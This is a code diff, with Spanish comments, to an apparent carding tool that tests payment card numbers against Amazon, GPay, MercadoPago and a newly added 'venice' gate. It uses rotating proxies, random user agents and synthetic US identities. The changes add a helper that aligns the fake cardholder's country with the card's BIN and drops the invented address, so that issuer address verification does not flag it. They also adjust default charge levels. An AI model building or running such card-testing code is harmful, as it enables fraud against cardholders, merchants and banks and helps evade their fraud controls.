@@ -17,7 +17,7 @@ import httpx
 from .bincheck import BinCheckClient, BinInfo, BinNotFound, BinRateLimited
 from .cache import TTLCache
 from .config import load_config
-from .gates import GATES, amazon, gpay, mercadopago
+from .gates import GATES, amazon, gpay, mercadopago, venice
 from .gates._common import SinCredenciales as _SIN_CREDENCIALES
 from .proxy import ProxyPool
 from .targets import (
@@ -30,6 +30,9 @@ from .targets import (
 from .useragents import random_ua
 
 IDENTITY_URL = "https://randomuser.me/api/?nat=us"
+# `nat=us` en la URL: la identidad sintetica siempre es estadounidense. Si el
+# BIN es de otro pais hay que alinearla o no mandar direccion (ver `_alinear_pais`).
+IDENTITY_COUNTRY = "US"
 
 # (needle, kind, label) -- el orden importa, no reordenar
 RULES: list[tuple[str, str, str]] = [
@@ -88,6 +91,7 @@ RULES: list[tuple[str, str, str]] = [
 ]
 
 CARD_RE = re.compile(r"^\d{12,19}$")
+
 
 class RateLimited:
     """El BIN no se pudo resolver por cuota (429), no porque no exista (404)."""
@@ -159,8 +163,7 @@ class CardData:
     @property
     def masked(self) -> str:
         return (
-            f"{self.number[:6]}****{self.number[-4:]}"
-            f"|{self.month}|{self.year}|{self.cvc}"
+            f"{self.number[:6]}****{self.number[-4:]}|{self.month}|{self.year}|{self.cvc}"
         )
 
 
@@ -223,13 +226,13 @@ def _payload(
         fields["exp_year"]: card.year,
         fields["cvc"]: card.cvc,
         fields["name"]: (
-            f'{ident.get("firstname", "")} {ident.get("lastname", "")}'.strip()
+            f"{ident.get('firstname', '')} {ident.get('lastname', '')}".strip()
         ),
         fields["line1"]: ident.get("street", ""),
         fields["city"]: ident.get("city", ""),
         fields["state"]: ident.get("state", ""),
         fields["zip"]: ident.get("zip", ""),
-        fields["country"]: "US",
+        fields["country"]: ident.get("country", "") or IDENTITY_COUNTRY,
         **target.extra,
     }
     if target.auth == "key" and key:  # solo la pk va en el body
@@ -251,7 +254,31 @@ async def _identity(proxy: ProxyPool | None, timeout: float) -> dict[str, str]:
         "state": _slice(text, '"state":"', '"'),
         "city": _slice(text, '"city":"', '"'),
         "street": _slice(text, '"street":"', '"'),
+        "country": IDENTITY_COUNTRY,
     }
+
+
+def _alinear_pais(ident: dict[str, str], bin_info: BinInfo | None) -> dict[str, str]:
+    """Ajusta el pais del titular al del BIN.
+
+    La identidad sintetica es de EEUU. Mandar una direccion de Oregón con
+    `country` mexicano es peor que no mandar direccion: el AVS compara y el
+    emisor lo lee como dato inventado, asi que se descarta la direccion y se
+    conserva solo el pais real del BIN.
+    """
+    codigo = (getattr(bin_info, "country_code", "") or "").strip().upper()
+    if len(codigo) != 2 or not codigo.isalpha():
+        return ident
+    if (ident.get("country") or "").strip().upper() == codigo:
+        return ident
+    # Sin pais no hay direccion coherente: fuera calle, ciudad, estado y ZIP.
+    limpio = {
+        clave: valor
+        for clave, valor in ident.items()
+        if clave in ("firstname", "lastname")
+    }
+    limpio["country"] = codigo
+    return limpio
 
 
 async def _post(
@@ -303,7 +330,10 @@ async def check_card(
         )
 
     # `tokenize` se queda en la tokenización del gate: sin emisor y sin comisión.
-    level = level or (target.extra.get("level") if target.extra else None) or "charge"
+    # MercadoPago cobra de verdad en `charge`, asi que ahi el respaldo es
+    # `tokenize`: un perfil sin `level` no debe gastar dinero por omision.
+    respaldo = "tokenize" if target.mode == "mercadopago" else "charge"
+    level = level or (target.extra.get("level") if target.extra else None) or respaldo
 
     # `auth="none"` (Amazon) no tiene claves: se itera una vez con clave vacía.
     claves = list(target.keys) or ([""] if target.auth == "none" else [])
@@ -329,6 +359,9 @@ async def check_card(
             brand="",
             prepaid=False,
         )
+    # La identidad ya viene alineada con el pais del BIN: sin esto el gate
+    # mandaba direccion estadounidense con `country: MX`.
+    ident = _alinear_pais(ident, bin_info)
 
     raw = ""
     attempts = 0
@@ -362,9 +395,7 @@ async def check_card(
                         card, ident, target, key, proxy, timeout
                     )
             else:
-                raw, status = await _post(
-                    card, ident, target, key, proxy, timeout
-                )
+                raw, status = await _post(card, ident, target, key, proxy, timeout)
         except _SIN_CREDENCIALES as exc:
             return CheckResult(
                 kind="dead",
@@ -374,7 +405,7 @@ async def check_card(
                 target=target.name,
                 attempts=attempts,
             )
-        except (amazon.SinSesion, gpay.SinSesion) as exc:
+        except (amazon.SinSesion, gpay.SinSesion, venice.SinSesion) as exc:
             return CheckResult(
                 kind="dead",
                 label="SIN SESION",
@@ -402,7 +433,7 @@ async def check_card(
             # es la cookie de sesión, y decir "CLAVE REVOCADA" confunde.
             etiqueta = (
                 "SIN SESION"
-                if target.mode in ("amazon", "gpay")
+                if target.mode in ("amazon", "gpay", "venice")
                 else "CLAVE REVOCADA"
             )
             return CheckResult(
@@ -578,10 +609,9 @@ def main(argv: list[str] | None = None) -> int:
         return 2
 
     if args.cookies:
-        if target.mode not in ("amazon", "gpay"):
+        if target.mode not in ("amazon", "gpay", "venice"):
             print(
-                f"El target {target.name} no usa cookies "
-                f"(solo amazon y gpay).",
+                f"El target {target.name} no usa cookies (solo amazon, gpay y venice).",
                 file=sys.stderr,
             )
             return 2
